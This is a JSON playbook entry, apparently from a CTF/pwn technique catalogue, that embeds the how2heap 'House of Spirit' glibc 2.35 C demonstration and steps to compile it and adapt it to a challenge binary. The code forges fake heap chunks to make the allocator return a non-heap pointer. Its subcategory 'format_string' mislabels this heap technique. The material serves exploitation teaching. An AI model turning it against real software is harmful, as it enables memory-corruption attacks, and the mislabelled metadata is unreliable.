@@ -1,0 +1,184 @@
+{
+  "id": "pwn-tech-how2heap-207fd7f946e5",
+  "technique_id": "TECH-DFCE4D9D6A0ACF24",
+  "name": "House of Spirit — how2heap glibc 2.35",
+  "category": "pwn",
+  "schema_category": "pwn",
+  "subcategory": "format_string",
+  "platform": "how2heap glibc 2.35",
+  "difficulty": "hard",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "glibc malloc",
+    "tcache",
+    "fastbin",
+    "unsorted bin",
+    "large bin"
+  ],
+  "description": "how2heap demonstration of House Of Spirit — how2heap glibc 2.35.",
+  "concept": "Understand and adapt the House Of Spirit — how2heap glibc 2.35 allocator technique.",
+  "objective": "Understand and adapt the House Of Spirit — how2heap glibc 2.35 allocator technique.",
+  "prerequisites": [],
+  "indicators": [
+    "heap challenge",
+    "allocator metadata corruption",
+    "overlapping chunks",
+    "tcache/fastbin/unsorted bin manipulation"
+  ],
+  "flag_method": {},
+  "lessons_learned": [
+    "Technique: House Of Spirit — how2heap glibc 2.35.",
+    "The glibc version determines which checks and metadata layouts apply."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "shellphish/how2heap",
+    "url": "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_spirit.c",
+    "author": "shellphish",
+    "license": "see repository",
+    "path": "glibc_2.35/house_of_spirit.c",
+    "commit": "0205b88e1da730f582de259f59638b10da4956e7",
+    "source_urls": [
+      "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_spirit.c"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/shellphish/how2heap/blob/0205b88e1da730f582de259f59638b10da4956e7/glibc_2.35/house_of_spirit.c"
+  ],
+  "source_repository": "shellphish/how2heap",
+  "author": "shellphish",
+  "license": "see repository",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T17:29:58.500516+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Converted from a how2heap C demonstration; the PoC was not executed.",
+  "when": {
+    "signals": [
+      "heap",
+      "allocator",
+      "how2heap",
+      "pwn"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "Read the demonstration and identify the corrupted allocator metadata.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_spirit.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n\nint main()\n{\n\tsetbuf(stdout, NULL);\n\n\tputs(\"This file demonstrates the house of spirit attack.\");\n\tputs(\"This attack adds a non-heap pointer into fastbin, thus leading to (nearly) arbitrary write.\");\n\tputs(\"Required primitives: known target address, ability to set up the start/end of the target memory\");\n\n\tputs(\"\\nStep 1: Allocate 7 chunks and free them to fill up tcache\");\n\tvoid *chunks[7];\n\tfor(int i=0; i<7; i++) {\n\t\tchunks[i] = malloc(0x30);\n\t}\n\tfor(int i=0; i<7; i++) {\n\t\tfree(chunks[i]);\n\t}\n\n\tputs(\"\\nStep 2: Prepare the fake chunk\");\n\t// This has nothing to do with fastbinsY (do not be fooled by the 10) - fake_chunks is just a piece of memory to fulfil allocations (pointed to from fastbinsY)\n\tlong fake_chunks[10] __attribute__ ((aligned (0x10)));\n\tprintf(\"The target fake chunk is at %p\\n\", fake_chunks);\n\tprintf(\"It contains two chunks. The first starts at %p and the second at %p.\\n\", &fake_chunks[1], &fake_chunks[9]);\n\tprintf(\"This chunk.size of this region has to be 16 more than the region (to accommodate the chunk data) while still falling into the fastbin category (<= 128 on x64). The PREV_INUSE (lsb) bit is ignored by free for fastbin-sized chunks, however the IS_MMAPPED (second lsb) and NON_MAIN_ARENA (third lsb) bits cause problems.\\n\");\n\tputs(\"... note that this has to be the size of the next malloc request rounded to the internal size used by the malloc implementation. E.g. on x64, 0x30-0x38 will all be rounded to 0x40, so they would work for the malloc parameter at the end.\");\n\tprintf(\"Now set the size of the chunk (%p) to 0x40 so malloc will think it is a valid chunk.\\n\", &fake_chunks[1]);\n\tfake_chunks[1] = 0x40; // this is the size\n\n\tprintf(\"The chunk.size of the *next* fake region has to be sane. That is > 2*SIZE_SZ (> 16 on x64) && < av->system_mem (< 128kb by default for the main arena) to pass the nextsize integrity checks. No need for fastbin size.\\n\");\n\tprintf(\"Set the size of the chunk (%p) to 0x1234 so freeing the first chunk can succeed.\\n\", &fake_chunks[9]);\n\tfake_chunks[9] = 0x1234; // nextsize\n\n\tputs(\"\\nStep 3: Free the first fake chunk\");\n\tputs(\"Note that the address of the fake chunk must be 16-byte aligned.\\n\");\n\tvoid *victim = &fake_chunks[2];\n\tfree(victim);\n\n\tputs(\"\\nStep 4: Take out the fake chunk\");\n\tprintf(\"Now the next calloc will return our fake chunk at %p!\\n\", &fake_chunks[2]);\n\tprintf(\"malloc can do the trick as well, you just need to do it for 8 times.\");\n\tvoid *allocated = calloc(1, 0x30);\n\tprintf(\"malloc(0x30): %p, fake chunk: %p\\n\", allocated, victim);\n\n\tassert(allocated == victim);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "understand-primitive",
+      "phase": "analysis",
+      "title": "Understand the allocator primitive",
+      "action": "Read the demonstration and identify the corrupted allocator metadata.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "compile-demo",
+      "phase": "exploitation",
+      "title": "Compile and run the demonstration",
+      "action": "Compile against the matching glibc and run the PoC. Observe the chunk states and the resulting overlap/arbitrary write.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gcc -g -o demo house_of_spirit.c && ./demo",
+      "code": "#include <stdio.h>\n#include <stdlib.h>\n#include <assert.h>\n\nint main()\n{\n\tsetbuf(stdout, NULL);\n\n\tputs(\"This file demonstrates the house of spirit attack.\");\n\tputs(\"This attack adds a non-heap pointer into fastbin, thus leading to (nearly) arbitrary write.\");\n\tputs(\"Required primitives: known target address, ability to set up the start/end of the target memory\");\n\n\tputs(\"\\nStep 1: Allocate 7 chunks and free them to fill up tcache\");\n\tvoid *chunks[7];\n\tfor(int i=0; i<7; i++) {\n\t\tchunks[i] = malloc(0x30);\n\t}\n\tfor(int i=0; i<7; i++) {\n\t\tfree(chunks[i]);\n\t}\n\n\tputs(\"\\nStep 2: Prepare the fake chunk\");\n\t// This has nothing to do with fastbinsY (do not be fooled by the 10) - fake_chunks is just a piece of memory to fulfil allocations (pointed to from fastbinsY)\n\tlong fake_chunks[10] __attribute__ ((aligned (0x10)));\n\tprintf(\"The target fake chunk is at %p\\n\", fake_chunks);\n\tprintf(\"It contains two chunks. The first starts at %p and the second at %p.\\n\", &fake_chunks[1], &fake_chunks[9]);\n\tprintf(\"This chunk.size of this region has to be 16 more than the region (to accommodate the chunk data) while still falling into the fastbin category (<= 128 on x64). The PREV_INUSE (lsb) bit is ignored by free for fastbin-sized chunks, however the IS_MMAPPED (second lsb) and NON_MAIN_ARENA (third lsb) bits cause problems.\\n\");\n\tputs(\"... note that this has to be the size of the next malloc request rounded to the internal size used by the malloc implementation. E.g. on x64, 0x30-0x38 will all be rounded to 0x40, so they would work for the malloc parameter at the end.\");\n\tprintf(\"Now set the size of the chunk (%p) to 0x40 so malloc will think it is a valid chunk.\\n\", &fake_chunks[1]);\n\tfake_chunks[1] = 0x40; // this is the size\n\n\tprintf(\"The chunk.size of the *next* fake region has to be sane. That is > 2*SIZE_SZ (> 16 on x64) && < av->system_mem (< 128kb by default for the main arena) to pass the nextsize integrity checks. No need for fastbin size.\\n\");\n\tprintf(\"Set the size of the chunk (%p) to 0x1234 so freeing the first chunk can succeed.\\n\", &fake_chunks[9]);\n\tfake_chunks[9] = 0x1234; // nextsize\n\n\tputs(\"\\nStep 3: Free the first fake chunk\");\n\tputs(\"Note that the address of the fake chunk must be 16-byte aligned.\\n\");\n\tvoid *victim = &fake_chunks[2];\n\tfree(victim);\n\n\tputs(\"\\nStep 4: Take out the fake chunk\");\n\tprintf(\"Now the next calloc will return our fake chunk at %p!\\n\", &fake_chunks[2]);\n\tprintf(\"malloc can do the trick as well, you just need to do it for 8 times.\");\n\tvoid *allocated = calloc(1, 0x30);\n\tprintf(\"malloc(0x30): %p, fake chunk: %p\\n\", allocated, victim);\n\n\tassert(allocated == victim);\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "The demo prints the corrupted state or the achieved overlap/write.",
+      "next_step": "",
+      "fallback": "Build with the matching glibc version and run under gdb/pwndbg.",
+      "risk": "low"
+    },
+    {
+      "id": "adapt-target",
+      "phase": "exploitation",
+      "title": "Adapt the primitive to the challenge",
+      "action": "Map the same allocator state to the target binary. Account for glibc version, tcache counts, safe-linking, and available leaks.",
+      "purpose": "",
+      "precondition": "",
+      "command": "gdb ./chall",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "A controlled overlap, arbitrary write, or tcache poisoning in the target.",
+      "next_step": "",
+      "fallback": "Re-check the glibc version and allocator layout; adjust chunk sizes and ordering.",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "gdb",
+    "pwndbg",
+    "gef",
+    "pwntools",
+    "glibc"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T17:29:58.500551+00:00",
+  "updated_at": "2026-11-27T17:38:42.468919+00:00"
+}
